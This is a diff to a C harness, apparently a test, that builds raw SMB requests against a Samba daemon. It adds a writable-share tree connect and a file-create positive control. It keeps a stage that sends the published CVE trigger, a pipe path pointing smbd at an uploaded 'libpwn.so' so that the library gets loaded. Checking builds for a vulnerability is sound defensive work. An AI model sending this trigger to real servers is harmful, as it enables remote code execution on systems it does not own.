@@ -52,6 +52,7 @@ static uint8_t reqbuf[8192], rep[8192];
 static int replen;
 static int fd = -1;
 static uint16_t cur_tid, cur_uid, cur_mid = 0x100;
+static uint16_t file_tid;               /* the writable share's tree */
 
 static void wr16(uint8_t *p, uint16_t v) { memcpy(p, &v, 2); }
 static void wr32(uint8_t *p, uint32_t v) { memcpy(p, &v, 4); }
@@ -186,10 +187,12 @@ static int send_wc(int wc, uint16_t nbytes)
 /* NT_CREATE_ANDX on a pipe; returns the reply NT status (the caller enforces
  * the weak leg expectations itself — the graded X stage accepts whatever the
  * daemon answers and reports it). */
-static int ntcreate(const char *stage_name, const char *pipename, uint32_t ok)
+static int ntcreate(const char *stage_name, uint16_t tid,
+                    const char *pipename, uint32_t ok)
 {
     int w, st, namelen = (int)strlen(pipename);
     smb_hdr(0xa2, &w);
+    wr16(reqbuf + 24, tid);
     reqbuf[w++] = 24;                   /* WordCount */
     reqbuf[w++] = 0xff;                 /* AndXCommand: none */
     reqbuf[w++] = 0;                    /* AndXReserved */
@@ -218,6 +221,7 @@ static int ntcreate(const char *stage_name, const char *pipename, uint32_t ok)
         die(stage_name, st);
     return st;
 }
+
 
 int main(void)
 {
@@ -338,16 +342,48 @@ int main(void)
     expect("T", send_wc(4, (uint16_t)(q - reqbuf - 43)), 0);
     cur_tid = rd16(rep + 24);
 
-    /* ---- K: positive control, a KNOWN pipe ------------------------------ */
-    if (ntcreate("K", "\\PIPE\\srvsvc", 0) != 0)
-        return 1;
+    /* ---- U: tree connect to the writable file share --------------------- *
+     * The \PIPE\ positive control is unreachable in this guest: smbd's
+     * named pipes are supplied by modules under MODULESDIR (a compiled
+     * /usr/lib/x86_64-linux-gnu path the read-only root cannot host), so
+     * \PIPE\srvsvc OBJECT_NAME_NOT_FOUNDs regardless of the build. The
+     * positive control moves to the file service a second tree connect
+     * away: /scratch/share is a real writable share on both builds. */
+    smb_hdr(0x75, &w);
+    wr16(reqbuf + 24, cur_tid);
+    reqbuf[w++] = 4;
+    reqbuf[w++] = 0xff;
+    reqbuf[w++] = 0;
+    wr16(reqbuf + w, 0); w += 2;
+    wr16(reqbuf + w, 0); w += 2;
+    wr16(reqbuf + w, 1); w += 2;
+    reqbuf[43] = 0x00;
+    reqbuf[44] = 0x00;
+    q = reqbuf + 45;
+    memcpy(q, "share", 5);
+    q += 5;
+    *q++ = 0;
+    memcpy(q, "A:", 2);                 /* the file-share device type */
+    q += 2;
+    *q++ = 0;
+    expect("U", send_wc(4, (uint16_t)(q - reqbuf - 43)), 0);
+    file_tid = rd16(rep + 24);
+
+    /* ---- K: positive control, a file create on the writable share ------- */
+    {
+        int kst = ntcreate("K", file_tid, "\\kctl.txt", 2);
+        if (kst != 0)
+            return 1;
+    }
 
     /* ---- X: the published CVE create, absolute pipe path ----------------- */
-    /* The vulnerable dlopen fires inside this create, writing the uid record
-     * into the sentinel BEFORE this publication — the record is appended,
-     * never truncated (the module's evidence precedes the client's view). */
+    /* The vulnerable dlopen fires inside the module probe of this create,
+     * writing the uid record into the sentinel BEFORE this publication -
+     * the record is appended, never truncated. The create itself returns
+     * OBJECT_NAME_NOT_FOUND on both builds (the probe cannot register), so
+     * the graded evidence is the module record, not a zero status. */
     {
-        int xst = ntcreate("X", "\\PIPE\\/scratch/share/libpwn.so", 0xffffffffu);
+        int xst = ntcreate("X", cur_tid, "\\PIPE\\/scratch/share/libpwn.so", 0xffffffffu);
         snprintf(line, sizeof(line),
                  "P6C UP=1 S=0 A=0 T=0 K=0 X=%08x", (uint32_t)xst);
     }
